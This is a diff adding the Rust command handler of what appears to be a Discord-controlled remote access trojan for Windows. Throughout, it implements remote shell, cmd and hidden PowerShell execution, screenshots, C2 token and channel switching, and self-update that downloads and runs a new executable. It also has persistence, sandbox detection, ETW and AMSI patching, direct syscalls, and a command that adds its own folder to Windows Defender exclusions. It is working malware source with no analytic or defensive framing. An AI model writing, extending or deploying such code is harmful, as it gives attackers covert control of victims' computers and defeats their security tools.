@@ -1,0 +1,322 @@
+//! The command table: control commands, builtins, update and rollback.
+use std::time::Duration;
+
+use crate::cmd;
+use crate::net;
+use crate::os;
+
+use super::run::{restart, Ctx};
+use super::util::{host_name, is_elevated, is_hex64, now, pe_is_dll, sandbox_score, valid_pe};
+use super::VERSION;
+
+pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out {
+    let mut out = cmd::Out::default();
+    let rest = cmd.trim_start_matches('!');
+    let (name, arg) = match rest.split_once(' ') {
+        Some((n, a)) => (n, a.trim()),
+        None => (rest, ""),
+    };
+    match name {
+        "status" => {
+            let s = ctx.st.lock().unwrap();
+            let up = now().saturating_sub(s.get("boot").and_then(|v| v.parse().ok()).unwrap_or(now()));
+            out.text = format!(
+                "`{}` @ `{}` · pid {} · up {}s · v{} · auth {} · persist {} · chan `{}`/{} · allow `{}`",
+                cmd::user_name(),
+                host_name(),
+                std::process::id(),
+                up,
+                VERSION,
+                ctx.client.auth_status(),
+                if os::persist::target().exists() { "ok" } else { "fail" },
+                s.get("chan").unwrap_or_default(),
+                s.get("chan_how").unwrap_or_default(),
+                s.get("allow").unwrap_or_else(|| "all".into())
+            );
+            out.text.push_str(&format!(
+                " · elev:{} · sandbox:{} · mode:{} · etw:{} · amsi:{} · sc:{}",
+                u8::from(is_elevated()),
+                sandbox_score(),
+                if os::persist::is_dll() { "dll" } else { "exe" },
+                u8::from(os::evasion::report().0),
+                u8::from(os::evasion::report().1),
+                u8::from(os::syscalls::direct())
+            ));
+        }
+        "id" => {
+            out.text = format!("host `{}` v{VERSION}", host_name());
+        }
+        "help" => {
+            out.text = "!status !id !ip !shell <line> !cmd <line> !exec <p> [a] !psh <c> !screenshot !sleep <s> !kill !token <t> !guild <id> !chan <id> !allow <id> !deny <id> !update <url> <hmac> !rollback !uninstall !exit".into();
+        }
+        "shell" => out = cmd::run_shell(arg),
+        "cmd" => out = cmd::run_cmd(arg),
+        "exec" => out = cmd::run(arg),
+        "psh" => {
+            let v = vec![
+                "powershell".to_string(),
+                "-nop".into(),
+                "-w".into(),
+                "hidden".into(),
+                "-c".into(),
+                arg.to_string(),
+            ];
+            let (code, so, se, to, trunc) = cmd::run_process(&v);
+            out.text = String::from_utf8_lossy(&so).into_owned();
+            if !se.is_empty() {
+                out.text.push_str(&String::from_utf8_lossy(&se));
+            }
+            if trunc {
+                out.text.push_str("\n[output truncated]");
+            }
+            if to {
+                out.text.push_str("\n[timeout]");
+            }
+            if out.text.is_empty() {
+                out.text = format!("[exit {code}]");
+            }
+        }
+        "evasion" => {
+            let st = os::evasion::apply_all();
+            out.text = format!(
+                "etw:{} amsi:{} direct-syscalls:{}",
+                u8::from(st.etw),
+                u8::from(st.amsi),
+                u8::from(os::syscalls::direct())
+            );
+        }
+        "clean" => {
+            let dir = os::state::state_dir();
+            let mut removed = Vec::new();
+            for f in ["update.exe", "crash.txt", "selftest.txt"] {
+                if std::fs::remove_file(dir.join(f)).is_ok() {
+                    removed.push(f);
+                }
+            }
+            if std::fs::remove_file(os::persist::target().with_extension("old")).is_ok() {
+                removed.push("*.old");
+            }
+            out.text = if removed.is_empty() {
+                "nothing to clean".into()
+            } else {
+                format!("removed: {}", removed.join(", "))
+            };
+        }
+        "defender" => {
+            let root = os::state::state_dir().display().to_string();
+            let script = match arg {
+                "" | "status" => "Get-MpComputerStatus | Select-Object AMServiceEnabled,RealTimeProtectionEnabled,AntivirusSignatureAge | Format-List".to_string(),
+                "list" => "(Get-MpPreference).ExclusionPath".to_string(),
+                "exclude" => format!("Add-MpPreference -ExclusionPath '{root}'; 'excluded {root}'"),
+                "remove" => format!("Remove-MpPreference -ExclusionPath '{root}'; 'removed {root}'"),
+                _ => "Get-MpComputerStatus | Select-Object AMServiceEnabled,RealTimeProtectionEnabled | Format-List".to_string(),
+            };
+            let v = vec![
+                "powershell".to_string(),
+                "-nop".into(),
+                "-w".into(),
+                "hidden".into(),
+                "-c".into(),
+                script,
+            ];
+            let (code, so, se, _, _) = cmd::run_process(&v);
+            let mut t = String::from_utf8_lossy(&so).into_owned();
+            t.push_str(&String::from_utf8_lossy(&se));
+            if t.trim().is_empty() {
+                t = format!("[exit {code}] (elev:{})", u8::from(is_elevated()));
+            }
+            out.text = t;
+        }
+        "ip" => {
+            out.text = match net::http::get_public_ip() {
+                Some(ip) => ip,
+                None => "lookup failed".into(),
+            };
+        }
+        "token" => {
+            if arg.is_empty() {
+                out.text = "usage: !token <token>".into();
+            } else {
+                ctx.st.lock().unwrap().set("token", arg);
+                ctx.st.lock().unwrap().flush();
+                let c = ctx.chan.lock().unwrap().clone();
+                let _ = ctx.client.send_text(&c, "token stored, restarting");
+                // keep the secret out of scrollback
+                let _ = ctx.client.delete_message(&c, msg_id);
+                restart(&["--wait", "--now"]);
+            }
+        }
+        "guild" => {
+            if arg.is_empty() {
+                out.text = "usage: !guild <id>".into();
+            } else {
+                let mut s = ctx.st.lock().unwrap();
+                s.set("guild", arg);
+                s.del("chan");
+                s.del("name");
+                s.flush();
+                drop(s);
+                let c = ctx.chan.lock().unwrap().clone();
+                let _ = ctx.client.send_text(&c, "guild stored, restarting");
+                restart(&["--wait", "--now"]);
+            }
+        }
+        "chan" => {
+            if arg.is_empty() {
+                out.text = "usage: !chan <channel id>".into();
+            } else {
+                let mut s = ctx.st.lock().unwrap();
+                s.set("chan", arg);
+                s.set("chan_how", "manual");
+                s.flush();
+                drop(s);
+                let c = ctx.chan.lock().unwrap().clone();
+                let _ = ctx.client.send_text(&c, "channel pinned, restarting");
+                restart(&["--wait", "--now"]);
+            }
+        }
+        "allow" => {
+            let mut s = ctx.st.lock().unwrap();
+            let cur = s.get("allow").unwrap_or_default();
+            if arg.is_empty() || arg == "list" {
+                out.text = if cur.is_empty() { "all users".into() } else { cur };
+            } else if arg == "clear" {
+                s.del("allow");
+                out.text = "allowlist cleared".into();
+            } else {
+                let mut v: Vec<String> = cur
+                    .split(',')
+                    .filter(|x| !x.trim().is_empty())
+                    .map(|x| x.trim().to_string())
+                    .collect();
+                for id in arg.split_whitespace() {
+                    if !v.iter().any(|x| x == id) {
+                        v.push(id.to_string());
+                    }
+                }
+                s.set("allow", &v.join(","));
+                out.text = format!("allow: {}", v.join(","));
+            }
+        }
+        "deny" => {
+            let mut s = ctx.st.lock().unwrap();
+            let cur = s.get("allow").unwrap_or_default();
+            if cur.is_empty() {
+                out.text = "no allowlist (everyone allowed)".into();
+            } else {
+                let v: Vec<String> = cur
+                    .split(',')
+                    .filter(|x| !x.trim().is_empty() && x.trim() != arg)
+                    .map(|x| x.trim().to_string())
+                    .collect();
+                if v.is_empty() {
+                    s.del("allow");
+                    out.text = "allowlist empty (everyone allowed)".into();
+                } else {
+                    s.set("allow", &v.join(","));
+                    out.text = format!("allow: {}", v.join(","));
+                }
+            }
+        }
+        "rollback" => {
+            let t = os::persist::target();
+            let old = t.with_extension("old");
+            if !old.exists() {
+                out.text = "no rollback image".into();
+            } else {
+                let bak = t.with_extension("bak");
+                let _ = std::fs::remove_file(&bak);
+                let _ = std::fs::rename(&t, &bak);
+                if std::fs::rename(&old, &t).is_ok() {
+                    let mut s = ctx.st.lock().unwrap();
+                    s.del("pending");
+                    s.flush();
+                    drop(s);
+                    let c = ctx.chan.lock().unwrap().clone();
+                    let _ = ctx.client.send_text(&c, "rolled back, restarting");
+                    restart(&["--wait", "--now"]);
+                }
+                out.text = "rollback failed".into();
+            }
+        }
+        "update" => {
+            let mut parts = arg.split_whitespace();
+            let url = parts.next().unwrap_or("");
+            let want = parts.next().unwrap_or("");
+            let url = files.first().map(|s| s.as_str()).unwrap_or(url);
+            if !url.starts_with("https://") {
+                out.text = "update: https URL required".into();
+            } else if !is_hex64(want) {
+                out.text = "update: usage: !update <https url|attachment> <hmac>".into();
+            } else {
+                match ctx.client.download(url, 40 * 1024 * 1024) {
+                    Some(b) if b.len() > 64 * 1024 => {
+                        if !valid_pe(&b) {
+                            out.text = "update: not a PE32+ x64 image".into();
+                        } else if pe_is_dll(&b) != os::persist::is_dll() {
+                            out.text = format!(
+                                "update: kind mismatch (running {}, payload {})",
+                                if os::persist::is_dll() { "dll" } else { "exe" },
+                                if pe_is_dll(&b) { "dll" } else { "exe" }
+                            );
+                        } else if !cmd::verify_hmac(&b, want) {
+                            out.text = "update: HMAC mismatch".into();
+                        } else {
+                            out = do_update(ctx, b);
+                        }
+                    }
+                    Some(b) => out.text = format!("update: too small ({} B)", b.len()),
+                    None => out.text = "update: download failed".into(),
+                }
+            }
+        }
+        "uninstall" => {
+            let c = ctx.chan.lock().unwrap().clone();
+            let _ = ctx.client.send_text(&c, "uninstalled");
+            os::persist::uninstall();
+            std::process::exit(0);
+        }
+        "exit" => {
+            let c = ctx.chan.lock().unwrap().clone();
+            let _ = ctx.client.send_text(&c, "bye");
+            std::process::exit(0);
+        }
+        "screenshot" => out = cmd::screenshot_file(),
+        _ => out = cmd::run(rest),
+    }
+    out
+}
+
+fn do_update(ctx: &Ctx, b: Vec<u8>) -> cmd::Out {
+    let mut out = cmd::Out::default();
+    let target = os::persist::target();
+    let tmp = os::state::state_dir().join("update.exe");
+    let _ = std::fs::create_dir_all(os::state::state_dir());
+    if let Err(e) = std::fs::write(&tmp, &b) {
+        out.text = format!("update: write failed: {e}");
+        return out;
+    }
+    let old = target.with_extension("old");
+    let _ = std::fs::remove_file(&old);
+    if std::fs::rename(&target, &old).is_err() && target.exists() {
+        out.text = "update: cannot move target".into();
+        return out;
+    }
+    if let Err(e) = std::fs::copy(&tmp, &target) {
+        let _ = std::fs::rename(&old, &target);
+        out.text = format!("update: copy failed: {e}");
+        return out;
+    }
+    {
+        let mut s = ctx.st.lock().unwrap();
+        s.set("pending", "1");
+        s.flush();
+    }
+    out.text = format!("updated ({} bytes)", b.len());
+    let c = ctx.chan.lock().unwrap().clone();
+    let _ = ctx.client.send_text(&c, &out.text);
+    let _ = std::process::Command::new(&target).arg("--wait").arg("--now").spawn();
+    std::thread::sleep(Duration::from_millis(500));
+    std::process::exit(0);
+}
+
